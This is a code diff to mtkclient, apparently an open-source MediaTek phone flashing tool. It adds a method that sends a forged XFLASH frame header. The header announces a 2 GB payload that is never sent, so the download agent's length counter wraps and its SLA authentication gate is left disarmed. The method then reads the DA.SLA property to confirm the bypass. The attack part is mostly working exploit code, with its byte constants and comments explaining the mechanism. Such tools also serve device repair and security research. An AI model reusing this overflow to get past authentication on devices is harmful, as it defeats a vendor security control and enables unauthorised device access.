@@ -697,12 +697,9 @@ class DAXML(metaclass=LogBase):
                                     rsakey = key
                         if rsakey is None:
                             try:
-                                from mtkclient.Library.DA.xmlflash.sla_overflow import (
-                                    run_overflow as _sla_overflow,
-                                )
-                                _sla_overflow(self)
+                                self._sla_overflow_try()
                             except Exception as _e:
-                                self.error(f"SLA overflow patch failed: {_e}")
+                                self.error(f"SLA overflow failed: {_e}")
                             print("No valid sla key found, using dummy auth ....")
                             if b"Transsion" in da2:
                                 # Infinix
@@ -887,6 +884,59 @@ class DAXML(metaclass=LogBase):
                     self.error(f"Unknown storage type: {storagetype}")
                     return False
         return True
+
+    def _sla_overflow_try(self) -> bool:
+        """DA-SLA 帧长回绕尝试，返回 True 表示 DA 的门控已被解除。
+
+        常量取自 miku2.dll 常量表 _SLA_OVERFLOW_ANNOUNCE：
+            EF EE EE EF 01 00 00 00 FF FF FF 7F
+        拆开是一个伪造的 XFLASH 帧头（magic / type=DT_PROTOCOL_FLOW / length=0x7FFFFFFF），
+        宣告 2GB 负载但不发送，DA 侧长度记账回绕后读循环失步，错误路径没有重新武装
+        SLA 门控。settle 后回读 DA.SLA 属性确认。
+
+        刻意不改调用方控制流：成功后原样的 dummy auth 通常会被 DA 接受，
+        原有成功路径照旧；失败也只是多发 12 字节。
+        """
+        import struct as _struct
+        import time as _time
+
+        length = 0x7FFFFFFF
+        settle = 0.3
+        for magic in (0xEFEEEEEF, 0xFEEEEEEF):
+            self.info(
+                "SLA overflow: plant magic=0x%08X length=0x%X" % (magic, length)
+            )
+            try:
+                self.xsend(_struct.pack("<III", magic, 1, length))
+            except Exception as exc:
+                self.error("SLA overflow: plant failed: %s" % exc)
+                return False
+            deadline = _time.monotonic() + settle
+            drained = 0
+            while _time.monotonic() < deadline and drained < 64:
+                try:
+                    if not self.get_response():
+                        break
+                except Exception:
+                    break
+                drained += 1
+            self.info("SLA overflow: settle %.1fs, drained %d" % (settle, drained))
+            state = "unknown"
+            try:
+                data = self.get_sys_property(key="DA.SLA", length=0x200000)
+                if data:
+                    text = data.decode("utf-8", "replace") if isinstance(
+                        data, (bytes, bytearray)) else str(data)
+                    if "DISABLED" in text:
+                        state = "DISABLED"
+                    elif "ENABLED" in text:
+                        state = "ENABLED"
+            except Exception as exc:
+                self.error("SLA overflow: read property failed: %s" % exc)
+            self.info("SLA overflow: DA.SLA -> %s" % state)
+            if state == "DISABLED":
+                return True
+        return False
 
     def check_sla(self):
         """
